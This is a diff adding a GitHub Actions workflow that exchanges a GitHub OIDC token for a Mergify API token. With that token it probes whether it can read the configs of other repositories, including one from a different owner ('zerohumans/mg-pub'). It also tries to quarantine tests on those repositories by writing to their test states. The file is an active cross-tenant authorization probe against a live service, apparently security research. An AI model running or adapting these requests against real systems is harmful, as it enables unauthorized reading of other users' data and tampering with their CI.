@@ -1,0 +1,28 @@
+name: oidc-scope
+on: workflow_dispatch
+permissions:
+  id-token: write
+  contents: read
+jobs:
+  t:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/github-script@v7
+        with:
+          script: |
+            const good = await core.getIDToken("https://api.mergify.com");
+            let r = await fetch("https://api.mergify.com/v1/ci/oidc/exchange",{method:"POST",headers:{"content-type":"application/json"},body:JSON.stringify({id_token:good})});
+            const j = await r.json();
+            const tok = j.token;
+            console.log("TOKENLEN", tok && tok.length, "STATUS", r.status);
+            const call = async (label,url,opts={}) => {
+              const rr = await fetch(url,{...opts,headers:{...(opts.headers||{}),authorization:`Bearer ${tok}`}});
+              console.log(label, rr.status, (await rr.text()).slice(0,140));
+            };
+            await call("OWN_CONFIG","https://api.mergify.com/v1/repos/purushothamanddev-a11y/b-oidc-aud/config");
+            await call("OTHER_CONFIG","https://api.mergify.com/v1/repos/purushothamanddev-a11y/b-hidden-secret/config");
+            await call("CROSSOWNER_CONFIG","https://api.mergify.com/v1/repos/zerohumans/mg-pub/config");
+            const ts = {method:"POST",headers:{"content-type":"application/json"},body:JSON.stringify({state:"quarantined",test_name:"oidc-scope-probe",reason:"scope probe"})};
+            await call("OWN_TS","https://api.mergify.com/v1/ci/purushothamanddev-a11y/repositories/b-oidc-aud/test-states",ts);
+            await call("OTHER_TS","https://api.mergify.com/v1/ci/purushothamanddev-a11y/repositories/b-hidden-secret/test-states",ts);
+            await call("CROSSOWNER_TS","https://api.mergify.com/v1/ci/zerohumans/repositories/mg-pub/test-states",ts);
